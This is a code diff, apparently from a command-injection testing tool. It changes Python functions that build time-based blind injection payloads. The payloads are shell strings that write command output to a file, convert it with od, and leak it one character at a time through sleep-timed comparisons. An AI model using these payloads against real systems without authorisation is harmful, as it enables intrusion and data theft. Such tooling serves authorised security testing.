@@ -91,10 +91,10 @@ def decision(separator, j, TAG, OUTPUT_TEXTFILE, timesec, http_request_method):
                 settings.RANDOM_VAR_GENERATOR + "1=${#" + settings.RANDOM_VAR_GENERATOR + "}" + separator +
                 "sleep $((" + str(timesec) + "*(" + str(j) + "==${" + settings.RANDOM_VAR_GENERATOR + "1})))"
                 )
-    elif separator in ("&", "&&", settings.PIPE_SEPARATOR) and checks.substitution_nests():
+    elif separator in ("&", "&&", "|", "||") and checks.substitution_nests():
       # The write leaves no output of its own, so the read right after it reads as one word -
       # which sequences the two without an operator between them.
-      payload = separator + tb_payloads._timed_comparison(timesec, j,
+      payload = tb_payloads._timed_lead(separator) + tb_payloads._timed_comparison(timesec, j,
                   tb_payloads._length_arg_expr(settings.CMD_SUB_PREFIX + checks.print_marker(TAG) + settings.FILE_WRITE_OPERATOR + OUTPUT_TEXTFILE + settings.CMD_SUB_SUFFIX +
                                                settings.CMD_SUB_PREFIX + "cat " + OUTPUT_TEXTFILE + settings.CMD_SUB_SUFFIX))
     elif separator == "&":
@@ -198,7 +198,7 @@ def cmd_execution(separator, cmd, j, OUTPUT_TEXTFILE, timesec, http_request_meth
                 settings.RANDOM_VAR_GENERATOR + "1=" + settings.CMD_SUB_PREFIX + "od -v -A n -t u1 <" + OUTPUT_TEXTFILE + settings.CMD_SUB_SUFFIX + separator +
                 checks.print_words("$" + settings.RANDOM_VAR_GENERATOR + "1") + " >" + OUTPUT_TEXTFILE
                 )
-    elif separator in ("&", "&&", settings.PIPE_SEPARATOR) and checks.substitution_nests():
+    elif separator in ("&", "&&", "|", "||") and checks.substitution_nests():
       arith_operator = "<=" if operator == "-le" else "=="
       # Every step is a substitution inside the one command, and they are expanded left to right:
       # the command runs, the file is flattened back over itself, the length is read off it, and
@@ -209,7 +209,7 @@ def cmd_execution(separator, cmd, j, OUTPUT_TEXTFILE, timesec, http_request_meth
                   settings.CMD_SUB_PREFIX + "cat " + OUTPUT_TEXTFILE + settings.CMD_SUB_SUFFIX)
       to_decimals = (settings.CMD_SUB_PREFIX + checks.print_words(settings.CMD_SUB_PREFIX + "od -v -A n -t u1 <" + OUTPUT_TEXTFILE + settings.CMD_SUB_SUFFIX) +
                      settings.FILE_WRITE_OPERATOR + OUTPUT_TEXTFILE + settings.CMD_SUB_SUFFIX)
-      payload = (separator +
+      payload = (tb_payloads._timed_lead(separator) +
                 tb_payloads._timed_comparison(timesec, j, tb_payloads._length_arg_expr(measured), arith_operator) +
                 to_decimals)
     elif separator == "&":
@@ -331,8 +331,8 @@ def get_char(separator, OUTPUT_TEXTFILE, num_of_chars, ascii_char, timesec, http
                 settings.RANDOM_VAR_GENERATOR + "=" + settings.CMD_SUB_PREFIX + "awk '{print$" + str(num_of_chars) + "}' <" + OUTPUT_TEXTFILE + settings.CMD_SUB_SUFFIX + separator +
                 "sleep $((" + str(timesec) + "*(" + str(ascii_char) + arith_operator + settings.RANDOM_VAR_GENERATOR + ")))"
                 )
-    elif separator in ("&", "&&", settings.PIPE_SEPARATOR) and checks.substitution_nests():
-      payload = separator + tb_payloads._timed_comparison(timesec, ascii_char,
+    elif separator in ("&", "&&", "|", "||") and checks.substitution_nests():
+      payload = tb_payloads._timed_lead(separator) + tb_payloads._timed_comparison(timesec, ascii_char,
                   settings.CMD_SUB_PREFIX + "awk '{print$" + str(num_of_chars) + "}' <" + OUTPUT_TEXTFILE + settings.CMD_SUB_SUFFIX, arith_operator)
     elif separator == "&&" :
       ampersand = "&"
